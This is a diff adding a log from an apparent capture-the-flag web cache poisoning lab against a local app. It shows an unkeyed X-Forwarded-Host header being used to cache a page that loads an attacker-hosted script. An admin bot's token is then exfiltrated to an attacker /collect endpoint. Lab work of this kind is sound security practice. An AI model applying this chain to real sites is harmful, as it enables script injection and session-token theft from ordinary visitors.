@@ -1,0 +1,27 @@
+[*] Look for cache headers and reflected request headers
+    X-Cache: MISS
+    body: <html><head><script src="http://localhost:5000/static/analytics.js"></script></head><body>Home</body></html>
+    X-Cache (again): HIT
+[*] Cache-buster param so tests don't poison real users, then probe X-Forwarded-Host
+    reflected: <html><head><script src="http://zq1.example/static/analytics.js"></script></head><body>Home</body></html>
+    plain request, same key: HIT <html><head><script src="http://zq1.example/static/analytics.js"></script></head><body>Hom
+[*] Header is unkeyed: a plain request gets the poisoned copy
+[*] The app appends /static/analytics.js to our host, so host the script at that path
+    hosted at: http://localhost:5001/page/static/analytics.js
+[*] Poison only lands on a MISS. Re-send until the cached copy expires (TTL ~10 s)
+    attempt 1: X-Cache=HIT
+    attempt 2: X-Cache=HIT
+    attempt 3: X-Cache=HIT
+    attempt 4: X-Cache=HIT
+    attempt 5: X-Cache=HIT
+    attempt 6: X-Cache=HIT
+    attempt 7: X-Cache=HIT
+    attempt 8: X-Cache=HIT
+    attempt 9: X-Cache=HIT
+    attempt 10: X-Cache=HIT
+    attempt 11: X-Cache=MISS
+    poisoned entry: <html><head><script src="http://localhost:5001/page/static/analytics.js"></script></head><body>Home</body></ht
+[*] Victim (admin bot) visits the normal URL
+    bot: {'bot': 'visited'}
+    exfil: {'args': {'c': 'admin_token=FLAG{unkeyed_header_poisoned_cache}'}, 'body': '', 'path': '/collect?c=admin_token%3DFLAG%7Bunkeyed_header_poisoned_cache%7D'}
+[+] FLAG: FLAG{unkeyed_header_poisoned_cache}
